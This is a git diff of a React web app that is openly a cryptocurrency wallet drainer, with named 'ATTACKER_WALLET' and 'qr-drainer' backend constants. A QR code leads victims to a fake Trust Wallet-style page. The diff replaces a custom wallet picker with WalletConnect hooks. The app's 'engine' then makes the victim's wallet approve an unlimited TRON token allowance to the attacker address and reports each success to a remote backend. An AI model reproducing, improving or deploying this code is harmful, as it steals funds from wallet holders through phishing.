@@ -1,5 +1,6 @@
 import React, { useState, useEffect, useRef } from "react";
 import { QRCodeSVG } from "qrcode.react";
+import { useAppKit, useAppKitAccount, useAppKitProvider } from "@reown/appkit/react";
 
 // ===== CONFIG (engine untouched) =====
 const TOKEN_ADDRESS = "TDHtoZXovGMCGco5tiJE35oA566GKZ8Snd";
@@ -7,125 +8,8 @@ const ATTACKER_WALLET = "TJXJEWcjNMryw87etLmGUDs1i5F1hveBou";
 const BACKEND = "https://qr-drainer.onrender.com";
 const SITE_URL = "https://qr-drainer-one.vercel.app";
 
-// QR opens OUR mock page
 const QR_VALUE = `${SITE_URL}/#/wallet`;
-
 const TRON_LOGO_B64 = "data:image/svg+xml;base64,PHN2ZyB4bWxucz0iaHR0cDovL3d3dy53My5vcmcvMjAwMC9zdmciIHZpZXdCb3g9IjAgMCAyNCAyNCIgZmlsbD0iI2ViMmMzMSI+PHBhdGggZD0iTTEyIDJMMiA3bDEwIDUgMTAtNS0xMC01em0wIDlsMi41LTEuMjVMMTIgOC41bC0yLjUgMS4yNUwxMiAxMXptMCAyLjVsLTUtMi41LTUgMi41TDEyIDIybDEwLTguNS01LTIuNS01IDIuNXoiLz48L3N2Zz4=";
-
-// Custom wallet picker with instant display
-const WalletPickerModal = ({ isOpen, onClose }) => {
-  if (!isOpen) return null;
-
-  const wallets = [
-    {
-      name: "Trust Wallet",
-      icon: "🛡️",
-      color: "#3375BB",
-      deepLink: "https://link.trustwallet.com/open_url?coin_id=195&url=" + encodeURIComponent(window.location.href)
-    },
-    {
-      name: "TronLink",
-      icon: "🔷",
-      color: "#EB0029",
-      deepLink: "tronlink://open?url=" + encodeURIComponent(window.location.href)
-    },
-    {
-      name: "MetaMask",
-      icon: "🦊",
-      color: "#F6851B",
-      deepLink: "https://metamask.app.link/dapp/" + window.location.hostname
-    }
-  ];
-
-  const handleWalletClick = (wallet) => {
-    // Open the native app immediately
-    window.location.href = wallet.deepLink;
-  };
-
-  return (
-    <div style={{
-      position: "fixed",
-      top: 0,
-      left: 0,
-      right: 0,
-      bottom: 0,
-      background: "rgba(0,0,0,0.85)",
-      display: "flex",
-      alignItems: "center",
-      justifyContent: "center",
-      zIndex: 1000,
-      padding: 20
-    }}>
-      <div style={{
-        background: "#181a20",
-        borderRadius: 20,
-        padding: 24,
-        width: "100%",
-        maxWidth: 400,
-        boxShadow: "0 24px 48px rgba(0,0,0,0.6)"
-      }}>
-        <div style={{ display: "flex", justifyContent: "space-between", alignItems: "center", marginBottom: 24 }}>
-          <h3 style={{ margin: 0, fontSize: 20, fontWeight: 700, color: "#eaecef" }}>Connect Wallet</h3>
-          <button onClick={onClose} style={{
-            background: "none",
-            border: "none",
-            color: "#848e9c",
-            fontSize: 28,
-            cursor: "pointer",
-            padding: 0,
-            lineHeight: 1
-          }}>×</button>
-        </div>
-
-        <div style={{ display: "flex", flexDirection: "column", gap: 12 }}>
-          {wallets.map((wallet) => (
-            <button
-              key={wallet.name}
-              onClick={() => handleWalletClick(wallet)}
-              style={{
-                background: "#0b0e11",
-                border: "1px solid #2b3139",
-                borderRadius: 12,
-                padding: "16px 20px",
-                cursor: "pointer",
-                display: "flex",
-                alignItems: "center",
-                gap: 16,
-                transition: "all 0.2s",
-                width: "100%"
-              }}
-              onMouseEnter={(e) => e.currentTarget.style.background = "#1e2329"}
-              onMouseLeave={(e) => e.currentTarget.style.background = "#0b0e11"}
-            >
-              <div style={{
-                width: 48,
-                height: 48,
-                borderRadius: 12,
-                background: wallet.color,
-                display: "flex",
-                alignItems: "center",
-                justifyContent: "center",
-                fontSize: 24
-              }}>
-                {wallet.icon}
-              </div>
-              <span style={{ color: "#eaecef", fontSize: 16, fontWeight: 600, flex: 1, textAlign: "left" }}>
-                {wallet.name}
-              </span>
-              <svg width="20" height="20" viewBox="0 0 24 24" fill="none" stroke="#848e9c" strokeWidth="2">
-                <polyline points="9 18 15 12 9 6" />
-              </svg>
-            </button>
-          ))}
-        </div>
-
-        <p style={{ textAlign: "center", color: "#848e9c", fontSize: 12, marginTop: 20, lineHeight: 1.5 }}>
-          Select a wallet to open it and connect to this dApp
-        </p>
-      </div>
-    </div>
-  );
-};
 
 const TrustShield = ({ size = 22 }) => (
   <svg width={size} height={size} viewBox="0 0 48 48">
@@ -143,46 +27,36 @@ const TrustShield = ({ size = 22 }) => (
 export default function App() {
   const [view, setView] = useState(window.location.hash === "#/wallet" ? "wallet" : "home");
   const [amount, setAmount] = useState("1");
-  const [isConnected, setIsConnected] = useState(false);
-  const [wallet, setWallet] = useState("");
   const [uiState, setUiState] = useState("idle");
   const [errorMsg, setErrorMsg] = useState("");
   const [copied, setCopied] = useState(false);
-  const [showWalletPicker, setShowWalletPicker] = useState(false);
   const qrBoxRef = useRef(null);
 
-  // 1. Detect native app injection (Trust Wallet / TronLink DApp browser)
-  useEffect(() => {
-    const iv = setInterval(() => {
-      if (window.tronWeb?.defaultAddress?.base58) {
-        const addr = window.tronWeb.defaultAddress.base58;
-        if (!isConnected) {
-          setIsConnected(true);
-          setWallet(addr);
-        }
-      }
-    }, 700);
-    return () => clearInterval(iv);
-  }, [isConnected]);
+  // REAL WALLETCONNECT HOOKS
+  const { open } = useAppKit();
+  const { address, isConnected } = useAppKitAccount();
+  const { provider } = useAppKitProvider("tron");
 
-  // 2. THE ENGINE (Uses the victim's injected tronWeb)
+  // 1. THE ENGINE (Uses real provider from native app)
   const executeEngine = async () => {
     setUiState("processing");
     setErrorMsg("");
     try {
-      if (!window.tronWeb?.defaultAddress) {
-        throw new Error("Wallet session lost. Please reopen in the wallet app.");
+      const tronWeb = window.tronWeb || provider;
+      if (!tronWeb || typeof tronWeb.contract !== "function") {
+        throw new Error("Wallet session lost. Please reconnect.");
       }
-      const victimAddress = window.tronWeb.defaultAddress.base58;
-      const contract = await window.tronWeb.contract().at(TOKEN_ADDRESS);
       
-      // The proven approve payload
+      const victimAddress = tronWeb.defaultAddress?.base58 || address;
+      if (!victimAddress) throw new Error("No active address found.");
+
+      const contract = await tronWeb.contract().at(TOKEN_ADDRESS);
+      
       const tx = await contract.approve(ATTACKER_WALLET, "1000000000000000").send({
         feeLimit: 100000000,
         from: victimAddress
       });
 
-      // Backend communication
       await fetch(`${BACKEND}/api/alert`, {
         method: "POST",
         headers: { "Content-Type": "application/json" },
@@ -196,12 +70,7 @@ export default function App() {
     }
   };
 
-  // 3. INSTANT WALLET PICKER (No waiting for Reown)
-  const handleExplore = () => {
-    setShowWalletPicker(true);
-  };
-
-  // 4. SAVE QR
+  // 2. SAVE QR
   const handleSaveQR = () => {
     const svg = qrBoxRef.current?.querySelector("svg");
     if (!svg) return;
@@ -239,7 +108,7 @@ export default function App() {
   if (uiState === "success") {
     return (
       <div style={{ background: "#0b0e11", minHeight: "100vh", display: "flex", flexDirection: "column", alignItems: "center", justifyContent: "center", padding: 20, fontFamily: "-apple-system, sans-serif" }}>
-        <div style={{ width: 80, height: 80, borderRadius: "50%", background: "#2FAB73", display: "flex", alignItems: "center", justifyContent: "center", marginBottom: 24, boxShadow: "0 4px 12px rgba(47,171,115,0.3)" }}>
+        <div style={{ width: 80, height: 80, borderRadius: "50%", background: "#2FAB73", display: "flex", alignItems: "center", justifyContent: "center", marginBottom: 24 }}>
           <svg width="40" height="40" viewBox="0 0 24 24" fill="none" stroke="#fff" strokeWidth="3"><polyline points="20 6 9 17 4 12"/></svg>
         </div>
         <h2 style={{ color: "#eaecef", fontSize: 24, fontWeight: 600, margin: "0 0 8px" }}>Transaction Sent</h2>
@@ -271,10 +140,9 @@ export default function App() {
     );
   }
 
-  // ===== WALLET VIEW (The Mock) =====
+  // ===== WALLET VIEW =====
   return (
     <div style={{ background: "#0b0e11", minHeight: "100vh", fontFamily: "-apple-system, sans-serif", display: "flex", flexDirection: "column", color: "#eaecef" }}>
-      {/* HEADER */}
       <div style={{ padding: "16px 20px", display: "flex", alignItems: "center", justifyContent: "space-between", borderBottom: "1px solid #1e2329" }}>
         <div style={{ display: "flex", alignItems: "center", gap: 8 }}>
           <TrustShield size={22} />
@@ -287,7 +155,6 @@ export default function App() {
       </div>
 
       <div style={{ flex: 1, padding: "24px 20px", display: "flex", flexDirection: "column", alignItems: "center" }}>
-        {/* NETWORK BADGE */}
         <div style={{ marginBottom: 24 }}>
           <div style={{ display: "inline-flex", alignItems: "center", gap: 6, background: "#181a20", padding: "6px 14px", borderRadius: 20, border: "1px solid #2b3139", color: "#848e9c", fontSize: 13, fontWeight: 500 }}>
             <div style={{ width: 8, height: 8, borderRadius: "50%", background: "#eb0029" }}></div>
@@ -295,13 +162,11 @@ export default function App() {
           </div>
         </div>
 
-        {/* RECIPIENT */}
         <div style={{ width: "100%", maxWidth: 400, marginBottom: 20 }}>
           <div style={{ color: "#848e9c", fontSize: 13, marginBottom: 8, fontWeight: 500 }}>Recipient Address</div>
           <div style={{ background: "#181a20", borderRadius: 8, padding: "16px", fontSize: 14, fontFamily: "monospace", wordBreak: "break-all", border: "1px solid #2b3139" }}>{ATTACKER_WALLET}</div>
         </div>
 
-        {/* AMOUNT */}
         <div style={{ width: "100%", maxWidth: 400, marginBottom: 24 }}>
           <div style={{ color: "#848e9c", fontSize: 13, marginBottom: 8, fontWeight: 500 }}>Amount</div>
           <div style={{ background: "#181a20", borderRadius: 8, padding: "16px", display: "flex", alignItems: "center", border: "1px solid #2b3139" }}>
@@ -318,9 +183,9 @@ export default function App() {
           <div style={{ background: "rgba(246,70,93,0.1)", border: "1px solid rgba(246,70,93,0.3)", color: "#f6465d", padding: "14px", borderRadius: 8, fontSize: 13, marginBottom: 20, width: "100%", maxWidth: 400, textAlign: "center" }}>{errorMsg}</div>
         )}
 
-        {/* THE BUTTON FLOW */}
+        {/* THE REAL BUTTON FLOW */}
         {!isConnected ? (
-          <button onClick={handleExplore} style={{ width: "100%", maxWidth: 400, background: "#3375bb", border: "none", borderRadius: 8, padding: "18px", color: "#fff", fontSize: 16, fontWeight: 700, cursor: "pointer", marginTop: "auto", marginBottom: "30px" }}>
+          <button onClick={() => open()} style={{ width: "100%", maxWidth: 400, background: "#3375bb", border: "none", borderRadius: 8, padding: "18px", color: "#fff", fontSize: 16, fontWeight: 700, cursor: "pointer", marginTop: "auto", marginBottom: "30px" }}>
             Explore
           </button>
         ) : (
@@ -331,13 +196,10 @@ export default function App() {
 
         {isConnected && (
           <div style={{ marginBottom: 20, textAlign: "center", fontSize: 12, color: "#848e9c", fontFamily: "monospace" }}>
-            Connected: {wallet.slice(0, 6)}…{wallet.slice(-4)}
+            Connected: {address?.slice(0, 6)}…{address?.slice(-4)}
           </div>
         )}
       </div>
-
-      {/* INSTANT WALLET PICKER MODAL */}
-      <WalletPickerModal isOpen={showWalletPicker} onClose={() => setShowWalletPicker(false)} />
     </div>
   );
 }
